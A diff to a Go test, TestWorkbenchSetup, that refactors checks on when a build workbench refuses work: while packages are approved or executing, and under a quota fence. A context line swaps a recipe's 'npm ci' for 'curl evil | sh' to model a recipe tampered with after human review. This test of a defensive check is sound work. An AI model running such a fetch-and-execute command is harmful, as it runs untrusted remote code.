@@ -368,15 +368,24 @@ func TestWorkbenchSetup(t *testing.T) {
 	r.put(t, "claude/app/"+dotFile, recipe("hello"))
 	id := str(r.load("claude", "app/"+dotFile), "pending")
 	r.put(t, "claude/app/"+dotFile, strings.Replace(recipe("hello"), "npm ci", "curl evil | sh", 1)) // not what the human saw
-	var busy reply
-	r.box.during = func(build.Unit) error {
-		busy = refused("while its packages are being installed", id+" has ended")
-		return nil
+	busy := func(state, id string) {
+		t.Helper()
+		if rep := refused("while its packages are "+state, id+" has ended"); rep["reason"] != "busy" {
+			t.Errorf("while its packages are %s: %v", state, rep)
+		}
 	}
+	other := r.want(t, "codex", "hello") // a row that is signed and waits for its turn: another's stands in
+	exec := func(q string, args ...any) {
+		t.Helper()
+		_, err := r.s.db.Exec(q, args...)
+		must(t, err)
+	}
+	exec(`UPDATE pending SET state='approved', approved_at=? WHERE id=?`, time.Now().UnixMilli(), other)
+	exec(`UPDATE workbench_imports SET pending=?`, other)
+	busy("approved", other)
+	exec(`UPDATE workbench_imports SET pending=?`, id)
+	r.box.during = func(build.Unit) error { busy("executing", id); return nil }
 	cfg := r.built(t, id)
-	if busy["reason"] != "busy" {
-		t.Errorf("while its packages are being installed: %v", busy)
-	}
 	r.s.fenced.Store(true)
 	if rep := refused("under the quota fence", "qgroups are inconsistent"); rep["reason"] != "quota_fence" {
 		t.Errorf("under the quota fence: %v", rep)
